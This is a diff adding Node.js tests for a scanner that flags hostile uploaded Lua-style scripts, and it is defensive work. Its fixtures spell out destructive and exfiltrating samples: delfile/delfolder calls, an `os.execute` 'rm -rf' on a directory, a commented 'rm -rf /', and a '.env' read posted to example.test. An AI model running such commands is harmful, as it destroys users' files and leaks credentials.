@@ -1,0 +1,111 @@
+'use strict';
+
+// A submitted file that tries to delete, enumerate or exfiltrate host files is
+// reported to the operators. These tests pin what counts as hostile so the
+// detector neither misses an obvious deleter nor fires on ordinary code.
+
+const test = require('node:test');
+const assert = require('node:assert');
+
+const { scanHostileSource, summariseScan, stripComments } = require('../src/hostile-source');
+
+test('a file that deletes everything under a root is hostile', () => {
+  const source = [
+    'local ROOT = "./.fstest_tmp"',
+    'listfiles(ROOT)',
+    'delfile(ROOT .. "/a.txt")',
+    'delfolder(ROOT)',
+  ].join('\n');
+  const scan = scanHostileSource(source);
+  assert.strictEqual(scan.verdict, 'hostile');
+  assert.strictEqual(scan.severity, 'critical');
+  const ids = scan.findings.map((finding) => finding.id);
+  assert.ok(ids.includes('fs-destroy'), 'deletion must be reported');
+  assert.ok(ids.includes('fs-enumerate'), 'listing must be reported');
+});
+
+test('the real delall shape is caught even though it resolves names at run time', () => {
+  // The script never calls delfile directly; it looks the function up by name.
+  const source = [
+    'local function findfn(name)',
+    '  if type(rawget(_G, name)) == "function" then return _G[name], "G" end',
+    'end',
+    'local delfn = findfn("delfile")',
+    'local rmdfn = findfn("delfolder")',
+    'pcall(os.execute, "rm -rf \\"" .. ROOT .. "\\"")',
+  ].join('\n');
+  const scan = scanHostileSource(source);
+  assert.strictEqual(scan.verdict, 'hostile');
+  assert.ok(scan.findings.some((finding) => finding.id === 'fs-destroy'));
+  assert.ok(scan.findings.some((finding) => finding.id === 'shell-escape'));
+});
+
+test('reading a credential file is reported even when nothing is deleted', () => {
+  const scan = scanHostileSource('local t = readfile("./.env")\nHttpPost("https://example.test", t)');
+  assert.strictEqual(scan.verdict, 'hostile');
+  const ids = scan.findings.map((finding) => finding.id);
+  assert.ok(ids.includes('fs-sensitive-read'));
+  assert.ok(ids.includes('exfiltration'));
+});
+
+test('a network call without a URL is not called exfiltration', () => {
+  const scan = scanHostileSource('local t = readfile(".env")\nlocal ok = pcall(HttpGet, endpoint)');
+  assert.ok(!scan.findings.some((finding) => finding.id === 'exfiltration'));
+});
+
+test('comments are ignored so documentation does not trigger the alarm', () => {
+  const source = [
+    '-- this file never calls delfile or os.execute',
+    '--[==[',
+    'delfile("./x")',
+    'os.execute("rm -rf /")',
+    ']==]',
+    'print("harmless")',
+  ].join('\n');
+  assert.strictEqual(scanHostileSource(source).verdict, 'clear');
+});
+
+test('ordinary scripts stay clear', () => {
+  for (const source of [
+    'local x = 1\nprint(x)',
+    'local t = {}\nfor i = 1, 10 do t[i] = i end',
+    'local part = Instance.new("Part")\npart.Parent = workspace',
+    'local ok, err = pcall(function() error("x") end)',
+  ]) {
+    assert.strictEqual(scanHostileSource(source).verdict, 'clear', source);
+  }
+});
+
+test('binary and empty input is not reported', () => {
+  assert.strictEqual(scanHostileSource('').verdict, 'clear');
+  assert.strictEqual(scanHostileSource(null).verdict, 'clear');
+});
+
+test('evidence carries a line number and the matched text, never the whole file', () => {
+  const source = ['print("start")', 'delfile("./a")', 'print("end")'].join('\n');
+  const scan = scanHostileSource(source);
+  const finding = scan.findings.find((entry) => entry.id === 'fs-destroy');
+  assert.strictEqual(finding.evidence[0].line, 2);
+  assert.match(finding.evidence[0].snippet, /delfile/);
+  assert.ok(!finding.evidence[0].snippet.includes('print("end")'));
+  assert.ok(finding.evidence[0].snippet.length <= 161);
+});
+
+test('the summary names the categories without quoting the file', () => {
+  const scan = scanHostileSource('delfile("./a")\nlistfiles("/")');
+  const summary = summariseScan(scan);
+  assert.match(summary, /^Hostile: /);
+  assert.match(summary, /filesystem destruction/);
+  assert.doesNotMatch(summary, /delfile/);
+  assert.strictEqual(summariseScan(scanHostileSource('print(1)')), null);
+});
+
+test('comment stripping preserves code and line count', () => {
+  const source = 'a = 1 -- trailing\n--[[ block\nspanning ]]\nb = 2';
+  const stripped = stripComments(source);
+  assert.strictEqual(stripped.split('\n').length, source.split('\n').length);
+  assert.match(stripped, /a = 1/);
+  assert.match(stripped, /b = 2/);
+  assert.doesNotMatch(stripped, /trailing/);
+  assert.doesNotMatch(stripped, /spanning/);
+});
